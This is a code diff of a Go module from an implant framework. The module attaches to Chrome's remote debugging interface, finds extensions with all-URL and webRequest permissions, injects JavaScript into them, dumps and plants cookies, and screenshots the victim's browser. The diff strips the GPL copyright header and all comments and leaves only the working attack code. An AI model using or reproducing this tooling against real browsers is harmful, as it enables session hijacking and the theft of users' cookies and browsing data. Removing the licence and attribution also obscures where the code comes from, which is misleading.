@@ -1,22 +1,5 @@
 package overlord
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2022  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
 	"context"
@@ -39,37 +22,28 @@ import (
 )
 
 const (
-	// AllURLs - All URLs permission
 	AllURLs = "<all_urls>"
 
-	// AllHTTP - All HTTP permission
 	AllHTTP = "http://*/*"
 
-	// AllHTTPS - All HTTP permission
 	AllHTTPS = "https://*/*"
 
-	// WebRequest - WebRequest permission
 	WebRequest = "webRequest"
 
-	// WebRequestBlocking - WebRequestBlocking permission
 	WebRequestBlocking = "webRequestBlocking"
 
-	// FetchManifestJS - Get extension manifest
 	FetchManifestJS = "(() => { return chrome.runtime.getManifest(); })()"
 )
 
 var (
-	// ErrTargetNotFound - Returned when a target cannot be found
 	ErrTargetNotFound = errors.New("target not found")
 )
 
-// ManifestBackground - An extension manifest file
 type ManifestBackground struct {
 	Scripts    []string `json:"scripts"`
 	Persistent bool     `json:"persistent"`
 }
 
-// Manifest - An extension manifest file
 type Manifest struct {
 	Name            string             `json:"name"`
 	Version         string             `json:"version"`
@@ -79,7 +53,6 @@ type Manifest struct {
 	Background      ManifestBackground `json:"background"`
 }
 
-// ChromeDebugTarget - A single debug context object
 type ChromeDebugTarget struct {
 	Description          string `json:"description"`
 	DevToolsFrontendURL  string `json:"devtoolsFrontendUrl"`
@@ -157,7 +130,6 @@ func containsAll(haystack []string, needles []string) bool {
 	return all
 }
 
-// ExecuteJS - injects a JavaScript code into a target
 func ExecuteJS(ctx context.Context, string, targetID string, jsCode string) ([]byte, error) {
 	targetInfo := findTargetInfoByID(ctx, targetID)
 	if targetInfo == nil {
@@ -172,7 +144,6 @@ func ExecuteJS(ctx context.Context, string, targetID string, jsCode string) ([]b
 	return result, err
 }
 
-// FindExtensionWithPermissions - Find an extension with a permission
 func FindExtensionWithPermissions(curse *core.CursedProcess, permissions []string) (*ChromeDebugTarget, error) {
 	targets, err := QueryExtensionDebugTargets(curse.DebugURL().String())
 	if err != nil {
@@ -193,10 +164,9 @@ func FindExtensionWithPermissions(curse *core.CursedProcess, permissions []strin
 			return &target, nil
 		}
 	}
-	return nil, nil // No targets, no errors
+	return nil, nil
 }
 
-// FindExtensionsWithPermissions - Find an extension with a permission
 func FindExtensionsWithPermissions(curse *core.CursedProcess, permissions []string) ([]*ChromeDebugTarget, error) {
 	targets, err := QueryExtensionDebugTargets(curse.DebugURL().String())
 	if err != nil {
@@ -221,7 +191,6 @@ func FindExtensionsWithPermissions(curse *core.CursedProcess, permissions []stri
 	return extensions, nil
 }
 
-// QueryDebugTargets - Query debug listener using HTTP client
 func QueryDebugTargets(debugURL string) ([]ChromeDebugTarget, error) {
 	resp, err := http.Get(debugURL)
 	if err != nil {
@@ -239,7 +208,6 @@ func QueryDebugTargets(debugURL string) ([]ChromeDebugTarget, error) {
 	return debugContexts, err
 }
 
-// QueryExtensionDebugTargets - Query debug listener using HTTP client for Extensions only
 func QueryExtensionDebugTargets(debugURL string) ([]ChromeDebugTarget, error) {
 	resp, err := http.Get(debugURL)
 	if err != nil {
@@ -270,12 +238,10 @@ func QueryExtensionDebugTargets(debugURL string) ([]ChromeDebugTarget, error) {
 	return extensionContexts, nil
 }
 
-// DumpCookies - Dump all cookies from the remote debug target
 func DumpCookies(curse *core.CursedProcess, webSocketURL string) ([]*network.Cookie, error) {
 	var cookies []*network.Cookie
 	var err error
 	dumpCookieTasks := chromedp.Tasks{
-		// read network values
 		chromedp.ActionFunc(func(ctx context.Context) error {
 			cookies, err = storage.GetCookies().Do(ctx)
 			if err != nil {
@@ -298,9 +264,7 @@ func SetCookie(curse *core.CursedProcess, webSocketURL string, host string, cook
 	var res string
 	setCookieTasks := chromedp.Tasks{
 		chromedp.ActionFunc(func(ctx context.Context) error {
-			// create cookie expiration
 			expr := cdp.TimeSinceEpoch(time.Now().Add(180 * 24 * time.Hour))
-			// add cookies to chrome
 			for i := 0; i < len(cookies); i += 2 {
 				err := network.SetCookie(cookies[i], cookies[i+1]).
 					WithExpires(&expr).
@@ -313,10 +277,6 @@ func SetCookie(curse *core.CursedProcess, webSocketURL string, host string, cook
 			}
 			return nil
 		}),
-		// navigate to site
-		// chromedp.Navigate(host),
-		// read the returned values
-		// chromedp.Text(`#result`, &res, chromedp.ByID, chromedp.NodeVisible),
 	}
 	taskCtx, taskCancel, cancel := GetChromeContext(webSocketURL, curse)
 	defer taskCancel()
@@ -329,7 +289,6 @@ func SetCookie(curse *core.CursedProcess, webSocketURL string, host string, cook
 	return res, nil
 }
 
-// Screenshot - Take a screenshot of a Chrome context
 func Screenshot(curse *core.CursedProcess, webSocketURL string, targetID string, quality int64) ([]byte, error) {
 	var result []byte
 	screenshotTask := chromedp.Tasks{
